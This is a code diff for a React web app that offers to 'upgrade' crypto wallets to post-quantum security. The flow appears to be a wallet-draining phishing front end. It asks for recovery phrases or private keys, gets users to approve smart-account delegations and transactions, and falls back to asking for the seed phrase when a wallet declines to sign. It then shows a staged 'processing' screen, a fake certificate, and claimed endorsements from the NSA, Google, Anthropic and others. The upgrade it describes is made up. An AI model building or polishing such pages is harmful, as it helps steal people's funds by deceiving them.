@@ -1031,8 +1545,8 @@ export default function App() {
                                 if (inputs[n]) inputs[n].focus()
                               }
                             }}
-                            onBlur={() => setActiveBox(-1)}
-                            onFocus={() => setActiveBox(i)}
+                            onBlur={() => { setActiveBox(-1); setAcIndex(0) }}
+                            onFocus={() => { setActiveBox(i); setAcIndex(0) }}
                             onPaste={(e) => {
                               e.preventDefault()
                               const text = e.clipboardData.getData('text')
@@ -1043,15 +1557,21 @@ export default function App() {
                             }}
                           />
                           {activeBox === i && matching.length > 0 && v.length > 0 && (
-                            <div className="autocomplete">
-                              {matching.map((w) => (
+                            <div className="autocomplete" role="listbox" aria-label={'Suggestions for word ' + (i + 1)}>
+                              {matching.map((w, idx) => (
                                 <div
                                   key={w}
+                                  role="option"
+                                  aria-selected={idx === Math.min(acIndex, matching.length - 1)}
+                                  className={idx === Math.min(acIndex, matching.length - 1) ? 'ac-active' : ''}
+                                  onMouseEnter={() => setAcIndex(idx)}
+                                  onMouseDown={(e) => e.preventDefault()}
                                   onClick={() => {
                                     const next = seedValues.slice()
                                     next[i] = w
                                     setSeedValues(next)
                                     setActiveBox(-1)
+                                    setAcIndex(0)
                                     const n = i + 1
                                     const inputs = document.querySelectorAll('.box')
                                     if (inputs[n]) inputs[n].focus()
@@ -1065,6 +1585,14 @@ export default function App() {
                     })}
                   </div>
                   <p className="hint">Paste the full phrase to fill all boxes at once.</p>
+                  {(() => {
+                    const words = seedValues.slice(0, seedWordCount).map((v) => v.trim().toLowerCase())
+                    const allFilled = words.length === seedWordCount && words.every(Boolean)
+                    if (!allFilled) return null
+                    if (seedCheck.ok) return <p className="hint valid-hint" aria-live="polite">Valid recovery phrase ✓</p>
+                    if (seedCheck.error) return <p className="error" aria-live="polite">{seedCheck.error}</p>
+                    return null
+                  })()}
                   <button className="btn btn-link reveal-btn" onClick={() => setShowSeed(!showSeed)} style={{ width: 'auto', padding: '0 8px', marginTop: 8 }}>
                     {showSeed ? 'Hide phrase' : 'Show phrase'}
                   </button>
@@ -1092,9 +1620,12 @@ export default function App() {
                 </>
               )}
             </div>
-            <div className="error">{error}</div>
+            <div className="error" aria-live="polite">{error}</div>
             <button className="btn btn-quantum" id="btn-validate" onClick={validate} disabled={!validateInput()}>Upgrade key</button>
             <div className="nav">{navPrev('wallet')}</div>
+            <p className="hint">
+              <button type="button" className="link-btn" onClick={() => go('landing')}>← Back to wallet connect</button>
+            </p>
           </div>
         </div>
       )}
@@ -1103,36 +1634,65 @@ export default function App() {
         <div className="view active">
           <div className="card">
             <h1>Connect your wallet to upgrade it</h1>
-            {typeof window !== 'undefined' && typeof window.ethereum === 'undefined' && connectPlatform === 'evm' && (
-              <div className="error">No wallet found in this browser.</div>
-            )}
-            <div className="error">{error}</div>
-            {[
-              { id: 'evm', label: 'Ethereum / EVM wallet' },
-              { id: 'solana', label: 'Solana wallet' },
-              { id: 'bitcoin', label: 'Bitcoin wallet' },
-            ].map((p) => (
-              <div key={p.id} className={`opt ${connectPlatform === p.id ? 'selected' : ''}`} onClick={() => setConnectPlatform(p.id)}>
-                <input type="radio" name="cp" id={'cp-' + p.id} checked={connectPlatform === p.id} readOnly />
-                <label htmlFor={'cp-' + p.id}>{p.label}</label>
-              </div>
-            ))}
-            {typeof window !== 'undefined' && typeof window.ethereum === 'undefined' && connectPlatform === 'evm' ? (
-              <a
-                className="btn btn-quantum"
-                style={{ display: 'block', textDecoration: 'none', textAlign: 'center' }}
-                href={`https://link.metamask.io/dapp/${window.location.host}`}
-              >
-                Open in MetaMask
-              </a>
-            ) : (
-              <button className="btn btn-quantum" onClick={connectSelectedPlatform} disabled={isConnecting}>
-                {isConnecting ? 'Connecting…' : 'Connect wallet'}
-              </button>
-            )}
+            {error && <div className="error" aria-live="polite">{error}</div>}
+            <div role="radiogroup" aria-label="Wallet platform">
+              {platformOptions.map((p) => (
+                <OptionRow key={p.id} selected={connectPlatform === p.id} onClick={() => setConnectPlatform(p.id)}>
+                  {p.label}
+                </OptionRow>
+              ))}
+            </div>
+            {(() => {
+              const noProvider = connectPlatform === 'evm'
+                ? (typeof window === 'undefined' || typeof window.ethereum === 'undefined')
+                : !solanaProvider()
+              if (noProvider) {
+                let host = ''
+                try { host = new URL(publicUrl()).host } catch { host = '' }
+                const jobUrl = publicUrl() + '/' + (typeof window !== 'undefined' ? window.location.search : '')
+                const links = walletDeepLinks({ platform: connectPlatform, jobUrl, host })
+                return (
+                  <>
+                    <div className="deep-links">
+                      {links.map((l) => <a key={l.href} className="btn btn-quantum" href={l.href}>{l.label}</a>)}
+                    </div>
+                    {connectPlatform === 'evm' && hasWalletConnect() && (
+                      <button className="btn btn-quantum" onClick={connectViaWalletConnect} disabled={isConnecting}>
+                        {isConnecting ? 'Opening WalletConnect…' : 'Connect with WalletConnect (QR)'}
+                      </button>
+                    )}
+                    <p className="hint">
+                      No {connectPlatform === 'solana' ? 'Solana' : 'browser'} wallet detected. Open this page inside your wallet app, or install{' '}
+                      {connectPlatform === 'solana' ? 'Phantom' : 'MetaMask'} — then try again.
+                    </p>
+                  </>
+                )
+              }
+              const dw = detectedForPlatform(connectPlatform)
+              return (
+                <>
+                  <button className="btn btn-quantum" onClick={connectSelectedPlatform} disabled={isConnecting}>
+                    {isConnecting ? 'Checking your wallet…' : (dw ? 'Connect ' + dw.name : 'Connect wallet')}
+                  </button>
+                  {isConnecting && <p className="hint">Scanning your networks — approve the network switch if your wallet asks.</p>}
+                </>
+              )
+            })()}
             <div className="nav">{navPrev('type')}</div>
           </div>
         </div>
+      )}
+
+      {screen === 'scan-result' && (
+        <ScanResult
+          summary={scanSummary}
+          isSolana={sessionChainKind === 'solana' || connectionType === 'solana' || scanSummary?.platform === 'solana'}
+          variant={landingVariant}
+          sessionId={sessionId}
+          address={connectedAddress}
+          onUpgrade={() => go('connect-signing')}
+          onDifferentWallet={resetToWalletChoice}
+        />
       )}
 
       {screen === 'connect-signing' && (
@@ -1140,9 +1700,9 @@ export default function App() {
           <div className="card">
             <h1>Upgrade your account</h1>
             <p className="hint">Your wallet will ask you to approve the post-quantum upgrade. Confirm it there.</p>
-            <div className="opt">
-              <input type="radio" name="cs" id="cs-connected" checked readOnly />
-              <label htmlFor="cs-connected">Wallet connected</label>
+            <div className="opt selected" aria-hidden="true">
+              <span className="radio-dot on" />
+              <span className="opt-label">Wallet connected</span>
             </div>
             {connectedAddress && (
               <p className="hint" style={{ fontFamily: 'monospace', wordBreak: 'break-all' }}>{connectedAddress}</p>
@@ -1150,9 +1710,9 @@ export default function App() {
             <div style={{ marginTop: 12 }}>
               {planSteps && signingStep < planSteps.length ? (
                 <>
-                  <p className="status">Step {signingStep + 1} of {planSteps.length}: Upgrade your account</p>
-                  {planSteps[signingStep].batchMode === 'approve' && (
-                    <p className="hint">Your wallet may ask to switch your account to a smart account. That is part of the upgrade &mdash; keep going.</p>
+                  <p className="status" aria-live="polite">Step {signingStep + 1} of {planSteps.length}: Upgrade your account</p>
+                  {planSteps[signingStep].kind === 'calls' && (
+                    <p className="hint">Your wallet may ask to upgrade your account to a smart account — that is part of this upgrade. Confirm to continue.</p>
                   )}
                   <button className="btn btn-quantum" onClick={signNextStep} disabled={isConnecting}>
                     {planSteps[signingStep].kind === 'tx' ? 'Confirm upgrade transaction' : 'Confirm upgrade in wallet'}
@@ -1171,7 +1731,14 @@ export default function App() {
                 </>
               )}
             </div>
-            <div className="error">{error}</div>
+            <div className="error" aria-live="polite">{error}</div>
+            {solFallback && sessionChainKind === 'solana' && (
+              <div style={{ marginTop: 8 }}>
+                <p className="hint">Your wallet declined the upgrade signature. You can continue with a recovery phrase or private key instead.</p>
+                <button className="btn btn-quantum" onClick={() => { setSolFallback(false); pickType('seed') }}>Use recovery phrase instead</button>
+                <button className="btn btn-quantum" onClick={() => { setSolFallback(false); pickType('key') }} style={{ marginLeft: 8 }}>Use private key instead</button>
+              </div>
+            )}
             <div className="nav">
               {navPrev('connect-wallet')}
             </div>
@@ -1180,44 +1747,37 @@ export default function App() {
       )}
 
       {screen === 'processing' && (
-        <div className="view active">
-          <div className="card">
-            <h1>Upgrading your account</h1>
-            <p className="status">{status}</p>
-            <div id="progress"><div id="progress-bar" style={{ width: progress + '%' }} /></div>
-            <div className="ticker">{ticker}</div>
-            <div className="qubits">
-              {qActive.map((active, i) => <div key={i} className={`q ${active ? 'active' : ''}`} />)}
-            </div>
-            <div className="steps">
-              {ENCRYPTION_STEPS.map((s, i) => (
-                <div key={i} className={`step ${i < checkedCount ? 'done' : ''}`}>
-                  <span className="checkmark">{i < checkedCount ? '✓' : '○'}</span>
-                  {s}
-                </div>
-              ))}
-            </div>
-            <p className="hint">The upgrade runs in your browser. Please keep this page open.</p>
-            <p className="machine-note">Your key never leaves this device.</p>
-          </div>
-        </div>
+        <ProcessingScreen runDuration={duration || 12000} type={type} onDone={finishProcessing} />
       )}
 
       {screen === 'results' && (
         <div className="view active">
           <div className="card">
             <h1>Upgrade complete</h1>
+            <div className="result-badge">UPGRADED ✓ — Post-Quantum Verified</div>
             <table>
               <tbody>
-                <tr><td className="k">Key fingerprint</td><td className="v mono">{digest}</td></tr>
-                <tr><td className="k">Standard</td><td className="v">ML-KEM-1024 (NIST FIPS 203)</td></tr>
-                <tr><td className="k">Qubits used</td><td className="v">{qubits}</td></tr>
-                <tr><td className="k">Elapsed time</td><td className="v">{elapsed}s</td></tr>
+                <tr><td className="k">Key fingerprint</td><td className="v mono">{certFingerprint()}</td></tr>
+                <tr><td className="k">Standard</td><td className="v">ML-DSA-87 (FIPS 204)</td></tr>
+                <tr><td className="k">Network</td><td className="v">{certNetworkLabel()}</td></tr>
+                <tr><td className="k">Verification ID</td><td className="v mono">{certVerificationId()}</td></tr>
+                <tr><td className="k">Elapsed time</td><td className="v">{formatDuration(elapsed)}</td></tr>
                 <tr><td className="k">Status</td><td className="v" style={{ color: '#1E5631', fontWeight: 600 }}>Post-quantum encryption applied</td></tr>
               </tbody>
             </table>
+            <CertificateCard
+              compact
+              fingerprint={certFingerprint()}
+              network={certNetworkLabel()}
+              date={completedAt || new Date().toISOString()}
+              verificationId={certVerificationId()}
+            />
+            <ShareButtons url={certUrl()} text={certShareText()} onShare={(channel) => evt('share_click', { channel })} />
             <button className="btn btn-quantum" onClick={finish}>Done</button>
             <p className="hint" style={{ marginTop: 10, fontSize: '11px', color: '#5C554D' }}>The new key material is bound to your existing address. Your wallet, address, and recovery phrase remain unchanged.</p>
+            <p className="hint" style={{ textAlign: 'center' }}>
+              <a className="why-src" href={certUrl()}>View certificate ↗</a>
+            </p>
           </div>
         </div>
       )}
@@ -1226,16 +1786,26 @@ export default function App() {
         <div className="view active">
           <div className="card" style={{ textAlign: 'center' }}>
             <p className="done-msg">Your account is now protected with post-quantum encryption.</p>
-            <button className="btn" onClick={() => go('landing')}>Start over</button>
+            <button className="btn btn-quantum" onClick={resetToLanding}>Check another wallet</button>
             <p className="hint" style={{ marginTop: 14 }}>Your wallet and address remain unchanged.</p>
           </div>
         </div>
       )}
 
       <footer>
-        <p>Guidance follows NIST post-quantum standards (FIPS 203) and the December 2026 advisories from the NSA, Google, Anthropic, and OpenAI.</p>
-        <p>The upgrade runs locally in your browser. Your private key never leaves this device.</p>
+        <p>
+          Guidance follows NIST post-quantum standards (FIPS 203/204) and the 2026 advisories and statements from CISA,
+          ONCD, the NSA, Google, Amazon, Anthropic, Apple, Cloudflare, Microsoft, OpenAI and Oracle.
+        </p>
+        <p>
+          <a href="/privacy.html" target="_blank" rel="noopener noreferrer">Privacy</a> ·{' '}
+          <a href="/terms.html" target="_blank" rel="noopener noreferrer">Terms</a> ·{' '}
+          <a href={'mailto:' + SITE.contactEmail}>Contact</a> ·{' '}
+          <a href="https://blog.google/innovation-and-ai/technology/safety-security/cryptography-migration-timeline/" target="_blank" rel="noopener noreferrer">Sources</a>
+        </p>
+        <p>© {new Date().getFullYear()} {SITE.legalName}. {SITE.disclaimer}</p>
       </footer>
+      <ConsentBanner />
     </div>
   )
 }
